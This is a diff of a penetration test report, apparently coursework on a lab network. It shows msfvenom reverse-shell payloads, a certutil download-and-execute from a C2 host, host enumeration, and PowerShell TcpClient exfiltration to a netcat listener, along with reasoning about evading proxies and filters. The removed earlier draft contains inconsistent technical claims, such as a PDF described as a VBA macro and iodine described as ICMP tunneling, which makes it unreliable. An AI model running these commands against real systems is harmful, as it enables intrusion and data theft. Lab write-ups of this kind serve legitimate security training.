@@ -1,113 +1,202 @@
-# Penetration Test Report: Acme Corp Internal Network
+# Penetration Test Report
 
-**Date:** October 12, 2026
+**Date:** December 9, 2026  
+**Tester:** Aoife  
+**Target Host:** 10.0.17.59 (DESKTOP-64LA2VE)  
+**Attacker (C2):** 10.0.17.42 (Kali)  
+**Objective:** Simulate initial access, reconnaissance, non-standard data exfiltration, and local privilege escalation.
 
-**Tester:** Aoife
+---
 
-**Target Host:** WS-ACME-042 (Windows 10 Pro)
+## Phase 0: RAT Development
 
-**Objective:** Validate internal lateral movement and privilege escalation controls.
+**Commands used:**
 
-## 1. Executive Summary
-
-The assessment identified a critical misconfiguration in the local security policy that allowed for local privilege escalation from standard user to SYSTEM. Additionally, unencrypted data staging practices were observed. These findings indicate a need for stricter application control policies and encryption requirements for temporary files.
-
-## 2. Methodology
-
-### Phase 1: Initial Access
-**Vector:** Spearphishing Attachment (VBA Macro)
-**Premise:** A malicious PDF disguised as an invoice was delivered to the target user.
-
-**Commands Used:**
 ```bash
-# Payload Generation
-msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.50.10 LPORT=443 -f exe -o payload.exe
-
-# Listener Setup
-use exploit/multi/handler
-set payload windows/x64/meterpreter/reverse_tcp
-set LHOST 192.168.50.10
-set LPORT 443
-run
+msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.42 LPORT=12443 -f exe -o /tmp/rat1.exe
+msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.42 LPORT=12555 -f exe -o /tmp/rat2.exe
 ```
 
-**Session Output Analysis:**
-Upon execution, the following session was established:
-`[*] Started reverse TCP handler on 192.168.50.10:443`
-`[-] Handler failed to receive a payload (timed out)` *(Note: Initial attempt failed due to firewall)*
-`[*] Meterpreter session 1 opened (192.168.50.10:443 -> 192.168.50.25:49822)`
+**Listener setup:**
 
-*   **ID:** Unique identifier for the session.
-*   **Type:** `meterpreter` indicates full-featured agent connection.
-*   **User:** `acme\jdoe` confirms initial foothold as standard user.
+```bash
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_https
+set LHOST 10.0.17.42
+set LPORT 12443
+run -j
+```
 
-### Phase 2: Enumeration
-**Modules Executed:**
+**Parameter Justifications:**
+- `LHOST=10.0.17.42` matches the Kali attack machine so the callback reaches the handler.
+- High ports (12443 / 12555) were selected for stealth and to avoid common port filtering.
+- `reverse_https` allows the traffic to blend with normal encrypted web traffic.
+- x64 payload matches the target system architecture.
 
-| Module | Command | Key Findings |
-| :--- | :--- | :--- |
-| sysinfo | `sysinfo` | Windows 10 Pro, Build 19045, x64 |
-| getprivs | `getprivs` | User is not in Administrators group |
-| hashdump | `hashdump` | Failed (requires SYSTEM) |
-| service scan | `service list` | Identified "PrintSpooler" running as SYSTEM |
+**Screenshots:**
+- `01_msfvenom_payloads.png` — msfvenom output for both payloads
+- `02_handler_started.png` — Handler started successfully
 
-**Custom Script:**
-Deployed `enum.ps1` to gather registry keys related to autoruns. Output appended to `staging_data.txt`.
+---
 
-**Staging:**
-Data compressed using `7z a -p[password] data.7z staging_data.txt`.
+## Phase 1: Initial Access
 
-### Phase 3: Exfiltration
-**Method:** ICMP Tunneling via `iodine`
-**Justification:** ICMP traffic is often allowed for network diagnostics and is rarely logged in detail by perimeter firewalls, unlike HTTP/HTTPS.
+**Vector:** Darknet Credential Simulation (Option B)  
+**Premise:** Valid credentials for the user `champuser` were obtained from a simulated darknet database breach and used to authenticate via RDP. Once on the host, the RAT was downloaded and executed using native CLI tools.
 
-**Detection Risk:**
-High volume of ICMP echo requests with large payloads may trigger IDS signatures for tunneling tools.
+**Commands executed on target:**
+
+```cmd
+certutil -urlcache -split -f http://10.0.17.42/rat1.exe %TEMP%\rat1.exe
+%TEMP%\rat1.exe
+```
+
+**Session verification:**
+
+```bash
+sessions -i 1
+getuid
+sysinfo
+```
+
+**Result:** Meterpreter session established as `DESKTOP-64LA2VE\champuser` (standard user).
+
+**Screenshots:**
+- `03_certutil_download.png` — certutil download success
+
+<img width="586" height="331" alt="4-2" src="https://github.com/user-attachments/assets/c2335f1a-4689-405b-8298-a8849488c482" />
+
+- `04_session_opened.png` — Meterpreter session opened
+
+<img width="498" height="141" alt="4-3" src="https://github.com/user-attachments/assets/0f959db6-c079-4e81-8d16-8597ef9415c3" />
+
+- `05_getuid_champuser.png` — getuid showing champuser and sysinfo output
+
+<img width="511" height="176" alt="5" src="https://github.com/user-attachments/assets/fdde3f0e-aea1-4e14-b529-8452b8eb77f2" />
+
+
+---
+
+## Phase 2: Host Enumeration and Data Staging
+
+**Meterpreter modules used:**
+
+| Module / Command                                   | Key Findings                                      |
+|----------------------------------------------------|---------------------------------------------------|
+| sysinfo                                            | Windows 10 1809 (Build 17763), x64                |
+| getuid                                             | DESKTOP-64LA2VE\champuser                         |
+| getprivs                                           | Only basic privileges present                     |
+| ps                                                 | Full process list                                 |
+| ipconfig                                           | IP 10.0.17.59/24                                  |
+| run post/multi/recon/local_exploit_suggester       | Multiple local privilege escalation candidates identified |
+
+**Custom Enumeration Script:**  
+A batch script (`enum.bat`) was created and executed to collect the required host information (current user/groups/privileges, processes, network connections, services, local users/groups, administrators, network configuration, firewall policy, ARP table, SMB sessions, and system information). Output was saved to `enum_results.txt` (116,775 bytes).
+
+**Compression / Staging:**
+
+```cmd
+tar -a -cf enum_data.zip enum_results.txt
+```
+
+**Screenshots:**
+- `07_ps_output.png` — ps output
+
+<img width="514" height="490" alt="6-1" src="https://github.com/user-attachments/assets/8c8f8df3-8c3b-4dc5-a2b0-2adc5e2aa583" />
+
+
+- `08_ipconfig.png` — ipconfig
+
+<img width="501" height="243" alt="6-2" src="https://github.com/user-attachments/assets/b70149a1-c9e5-4165-9505-526a493e3242" />
+
+
+- `09_local_exploit_suggester.png` — local_exploit_suggester results
+
+<img width="504" height="475" alt="6-3" src="https://github.com/user-attachments/assets/a4e36f7b-505c-4025-aa9f-2a8def94ae83" />
+
+
+- `10_getprivs.png` — getprivs
+
+<img width="498" height="172" alt="7" src="https://github.com/user-attachments/assets/df33f011-e3eb-46dc-a236-679303359e4c" />
+
+
+- `11_enum_results_created.png` — enum_results.txt created (dir)
+
+<img width="472" height="346" alt="9" src="https://github.com/user-attachments/assets/4374d6a5-8fd1-4ce7-b475-18131b668dab" />
+
+
+
+- `12_enum_data_zip.png` — enum_data.zip created
+
+<img width="507" height="198" alt="10" src="https://github.com/user-attachments/assets/9523e0a4-1a15-492a-be4c-710fa429bd30" />
+
+
+---
+
+## Phase 3: Non-Standard Data Exfiltration
+
+**Method:** Raw TCP transfer using PowerShell `TcpClient` on the target and `netcat` listener on the C2 server (port 13337).
+
+**Justification:**  
+This method avoids HTTP/HTTPS entirely, bypassing web proxies, URL filters, and common HTTP-based detection rules. The traffic appears as generic TCP on a high port.
+
+**Detection Opportunities:**  
+- Outbound connection to an uncommon high port  
+- Large data transfer over non-standard protocol  
+- Lack of expected application-layer protocol (HTTP, SMB, etc.)
+
+**Commands:**
+
+Kali listener:
+```bash
+nc -lvnp 13337 > enum_data.zip
+```
+
+Windows transfer:
+```cmd
+powershell -Command "$c=New-Object Net.Sockets.TcpClient('10.0.17.42',13337);$s=$c.GetStream();$f=[IO.File]::ReadAllBytes('enum_data.zip');$s.Write($f,0,$f.Length);$s.Close();$c.Close()"
+```
 
 **Verification on C2:**
+
 ```bash
-$ iodined -f -n -P [password] 192.168.50.10:53 data.7z
-[+] Tunnel established
-[+] Transferred 45KB
-$ ls -l data.7z
--rw-r--r-- 1 user user 45000 Oct 12 14:22 data.7z
+ls -l enum_data.zip
+unzip -l enum_data.zip
+unzip enum_data.zip
+head -50 enum_results.txt
 ```
 
-### Phase 4: Privilege Escalation
-**Vulnerability:** CVE-2023-XXXXX (Hypothetical Print Spooler Flaw)
-**Root Cause:** The service allows standard users to write to a shared memory object that is later read by the SYSTEM process without sanitization.
-**Exploit Mechanism:** Crafted a malicious DLL that, when loaded into the spooler context, executes a reverse shell as SYSTEM.
+File integrity confirmed (size matched, contents readable).
 
-**Verification:**
-```bash
-meterpreter > getuid
-Server username: NT AUTHORITY\SYSTEM
-```
+**Screenshots:**
+- `13_nc_listener.png` — nc listener receiving the connection
 
-**C2 Verification (vssadmin):**
-```bash
-meterpreter > shell
-Microsoft Windows [Version 10.0.19045.3803]
-C:\Windows\system32>vssadmin list shadows
-shadowset {a1b2c3d4-...} created at: 2023-10-12T14:30:00.1234567Z
-```
+<img width="473" height="109" alt="11-2" src="https://github.com/user-attachments/assets/c3645b90-3d7c-43da-9d16-77b5c3f3dc2c" />
 
-### Phase 5: Log Analysis
-**Sysmon Event ID 1 Findings:**
 
-**NOTE: Copy and paste your Sysmon logs into Claude and have it format it like the table below.**
+- `14_ls_enum_data.png` — ls -l showing correct file size
 
-| Timestamp | Process | Parent | Command Line |
-| :--- | :--- | :--- | :--- |
-| 14:20:01 | `WINWORD.EXE` | `explorer.exe` | `C:\Users\jdoe\Desktop\Invoice.pdf` | 
-| 14:20:05 | `cmd.exe` | `WINWORD.EXE` | `cmd /c certutil -urlcache -split -f http://...` | 
-| 14:25:10 | `powershell.exe` | `explorer.exe` | `powershell -enc JABzAD0A...` |
-**Analysis:**
-The initial macro execution spawned `cmd.exe` from `WINWORD.EXE`, which is a strong indicator of compromise. However, the subsequent PowerShell execution was obfuscated and did not trigger standard AMSI logging due to a misconfigured policy.
 
-## 3. Recommendations
 
-1.  Implement Application Control (WDAC) to prevent Office applications from spawning command interpreters.
-2.  Enable PowerShell Script Block Logging to capture encoded commands.
-3.  Patch the Print Spooler service or disable it if not required.
-```
+- `15_unzip_and_content.png` — unzip listing and sample of extracted content
+
+<img width="489" height="409" alt="12" src="https://github.com/user-attachments/assets/089d8fc6-a6fc-4a71-8b18-54efd75939fa" />
+
+
+---
+
+## Phase 4: Local Privilege Escalation
+
+*(To be completed)*
+
+---
+
+## Phase 5: Log Analysis and Detection Evasion Review
+
+*(To be completed)*
+
+---
+
+## Recommendations
+
+*(To be completed after Phase 4 & 5)*
